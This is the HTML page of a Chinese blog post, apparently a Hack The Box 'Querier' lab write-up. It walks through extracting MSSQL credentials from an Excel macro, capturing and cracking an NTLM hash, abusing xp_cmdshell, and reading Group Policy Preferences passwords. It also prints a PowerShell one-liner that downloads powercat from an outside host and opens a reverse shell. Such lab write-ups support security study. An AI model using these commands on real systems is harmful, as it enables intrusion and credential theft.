@@ -1,0 +1,421 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介：querier是第二台windows靶机, 与第一台的风格完全不同, 这台靶机学到了很多windows下提权的思路和信息收集的工具. 该靶机的思路是:public share -&gt; xlsm file -&gt; mssql user -&gt; mssql sa -&gt; group policy preferences 靶机状态: 已完成。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB-Windows-Querier">
+<meta property="og:url" content="https://owefsad.github.io/HTB-windows-querier.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介：querier是第二台windows靶机, 与第一台的风格完全不同, 这台靶机学到了很多windows下提权的思路和信息收集的工具. 该靶机的思路是:public share -&gt; xlsm file -&gt; mssql user -&gt; mssql sa -&gt; group policy preferences 靶机状态: 已完成。">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB_windows_querier_nmap.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB-windows-querier-smb_guest.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB-windows-querier-smbserver-ntlmhash.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB_windows_querier_hashcat.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB_windows_querier_user_smbmap.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB_windows_querier_usertxt.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB_windows_querier_administrator.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB_windows_querier_roottxt.png">
+<meta property="og:image" content="https://owefsad.github.io/HTB-windows-querier/HTB_windows_querier_reverse_shell.png">
+<meta property="article:published_time" content="2019-04-18T16:26:20.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:32.959Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="privilege_escalation">
+<meta property="article:tag" content="excel macros">
+<meta property="article:tag" content="smb share">
+<meta property="article:tag" content="MS-Sql">
+<meta property="article:tag" content="ntlmhash">
+<meta property="article:tag" content="Group Policy Preferences">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://owefsad.github.io/HTB-windows-querier/HTB_windows_querier_nmap.png">
+
+
+<link rel="canonical" href="https://owefsad.github.io/HTB-windows-querier.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/HTB-windows-querier.html","path":"HTB-windows-querier.html","title":"HTB-Windows-Querier"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>HTB-Windows-Querier | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E5%B7%A5%E5%85%B7-Keys"><span class="nav-number">1.</span> <span class="nav-text">工具 &amp;&amp; Keys</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/HTB-windows-querier.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="HTB-Windows-Querier | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          HTB-Windows-Querier
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-04-19 00:26:20" itemprop="dateCreated datePublished" datetime="2019-04-19T00:26:20+08:00">2019-04-19</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介：<br>querier是第二台windows靶机, 与第一台的风格完全不同, 这台靶机学到了很多windows下提权的思路和信息收集的工具. 该靶机的思路是:<br>public share -&gt; xlsm file -&gt; mssql user -&gt; mssql sa -&gt; group policy preferences</p>
+<p>靶机状态: 已完成。</p>
+<span id="more"></span>
+
+<blockquote>
+<p>MSRPC、NetBIOS、SMB、MSSQL、WinRM</p>
+</blockquote>
+<p>拿到靶机先扫描一波tcp端口<code>./mnmap.sh 10.10.10.125 1000</code>, 扫完之后很懵逼, 没怎么打过windows靶机一时不知道怎么收集信息怎么深入到下一步了.<br><img src="/HTB-windows-querier/HTB_windows_querier_nmap.png" alt="HTB_windows_querier_nmap"></p>
+<p>139端口为NetBIOS服务、445端口属于SMB服务、1433端口mssql服务、5985和47001端口为WinRM服务、135和49664-49671端口为MSRPC服务, 从1433端口的详细信息中找到<strong>主机名QUERIER</strong>、<strong>域HTB</strong>、<strong>DNS域HTB.LOCAL</strong>,  操作系统最有可能是xp、win7、Server2012。</p>
+<blockquote>
+<p>xlsm find account</p>
+</blockquote>
+<p>windows系统中默认存在一个<strong>guest</strong>账号, 使用smb工具连接smb服务的时候指定用户名为guest即可找到一个reports的共享目录, 目录中有一个xlsm文件.<br><img src="/HTB-windows-querier/HTB-windows-querier-smb_guest.png" alt="HTB-windows-querier-smb_guest"></p>
+<p>xlsm文件为带宏的excel文件, 将xlsm文件复制为zip或rar文件然后解压, 可以在其中的xl目录下找到一个**.bin**的宏文件. </p>
+<p>通过<strong>olevba</strong>对bin格式的vpa宏文件进行反编译, 查看宏代码及其中硬编码的mssql账号和密码:<code>reporting / PcwTWTHRwryjc$c6</code></p>
+<blockquote>
+<p>mssql stellar ntlm hash</p>
+</blockquote>
+<p>用<strong>mssql_client</strong>登陆sqlserver数据库, 发现这是一个低权限账号, 从数据库中搜索之后没有任何发现, 尝试之后通过<strong>xp_dirtree</strong>存储过程获取到运行mssql服务的用户的ntlm hash值, 用hashcat和rockyou.txt对ntlm hash进行爆破, 找到高权限账号密码<code>mssql-svc / corporate568</code><br><img src="/HTB-windows-querier/HTB-windows-querier-smbserver-ntlmhash.png" alt="HTB-windows-querier-smbserver-ntlmhash"><br><img src="/HTB-windows-querier/HTB_windows_querier_hashcat.png" alt="HTB_windows_querier_hashcat"></p>
+<blockquote>
+<p>mssql find user.txt and root.txt</p>
+</blockquote>
+<p>用mssql-svc账号登陆mssql后, 开启xp_cmdshell, 用xp_cmdshell读取mssql-svc账号桌面下的user.txt<br><img src="/HTB-windows-querier/HTB_windows_querier_user_smbmap.png" alt="HTB_windows_querier_user_smbmap"></p>
+<p>由于对mssql的不熟悉, 执行xp_cmdshell的时候发现无法直接用<code>type &lt;full path&gt;</code>读取文件, 因此通过连接符来读取<br><img src="/HTB-windows-querier/HTB_windows_querier_usertxt.png" alt="HTB_windows_querier_usertxt"></p>
+<p>然后经过windows提权的各种ps脚本一通乱跑, 从<strong>组策略首选项</strong>的历史文件<strong>groups.xml</strong>中找到administrator的账号和加密后的密码。拿到账号密码之后尝试用ps运行子进程来读取root.txt但都以失败而告终, 不知道卡在来什么地方。<br>通过smbmap查看账号对共享目录的操作权限, 用smbclient登陆administrator账号, 下载root.txt并读取<br><img src="/HTB-windows-querier/HTB_windows_querier_administrator.png" alt="HTB_windows_querier_administrator"></p>
+<p>root.txt<br><img src="/HTB-windows-querier/HTB_windows_querier_roottxt.png" alt="HTB_windows_querier_roottxt"></p>
+<p>由于论坛上由大佬提出无法获取reverse shell, 于是尝试来一下, 用<code>xp_cmdshell powershell -noprofile IEX(New-Object System.Net.Webclient).DownloadString(\&quot;http://10.10.15.77/powercat.ps1\&quot;);powercat -c 10.10.15.77 -p 2145 -e powershell</code>即可获取powershell反弹shell<br><img src="/HTB-windows-querier/HTB_windows_querier_reverse_shell.png" alt="HTB_windows_querier_reverse_shell"></p>
+<h2 id="工具-Keys"><a href="#工具-Keys" class="headerlink" title="工具 &amp;&amp; Keys"></a>工具 &amp;&amp; Keys</h2><p>完成本靶机使用的工具:<br><a target="_blank" rel="noopener" href="https://github.com/ShawnDEvans/smbmap">smbmap</a><br>smbclient<br><a target="_blank" rel="noopener" href="https://github.com/decalage2/oletools/blob/master/oletools/olevba.py">olevba</a><br><a target="_blank" rel="noopener" href="https://github.com/SecureAuthCorp/impacket">mssqlclient</a><br><a target="_blank" rel="noopener" href="https://github.com/SecureAuthCorp/impacket">msbserver</a><br><a target="_blank" rel="noopener" href="https://github.com/hashcat/hashcat">hashcat</a><br><a target="_blank" rel="noopener" href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1">powerup</a><br><a target="_blank" rel="noopener" href="https://github.com/besimorhino/powercat">powercat</a></p>
+<p>在用工具完成靶机的过程中, 遇到了很多问题:<br>1.smbmap和smbclient已知无法连接, 经排查是网络问题, 重启vpn、多运行几次工具即可<br>2.拿到账号后无法用mssqlclient登陆数据库, 经过尝试发现遇到的问题是reporting密码中含有的<code>$</code>为shell关键字, 用于获取变量, 可通过转义字符<code>\</code>进行转义或在弹出输入密码的提示框后输入; mssql的认证方式有用户认证和windows账号认证两种, 由于reporting账号是windows账号, 因此需要增加参数**-windows-auth<strong>进行登陆或指定主机名</strong>querier&#x2F;reporting**进行登陆, 后者在mssql客户端工具上经过尝试可行, 未在mssqlclient上进行尝试<br>3.hashcat破解ntlm hash之后的密码写入原ntlm hash文件的末尾</p>
+<p>关于更多windows下渗透的工具, 请参考<strong>Pentesting test in windows</strong></p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/privilege-escalation/" rel="tag"># privilege_escalation</a>
+              <a href="/tags/excel-macros/" rel="tag"># excel macros</a>
+              <a href="/tags/smb-share/" rel="tag"># smb share</a>
+              <a href="/tags/MS-Sql/" rel="tag"># MS-Sql</a>
+              <a href="/tags/ntlmhash/" rel="tag"># ntlmhash</a>
+              <a href="/tags/Group-Policy-Preferences/" rel="tag"># Group Policy Preferences</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/HTB-linux-chaos.html" rel="prev" title="HTB-Linux-Chaos">
+                  <i class="fa fa-angle-left"></i> HTB-Linux-Chaos
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/HTB-windows-Netmon.html" rel="next" title="HTB_windows_Netmon">
+                  HTB_windows_Netmon <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
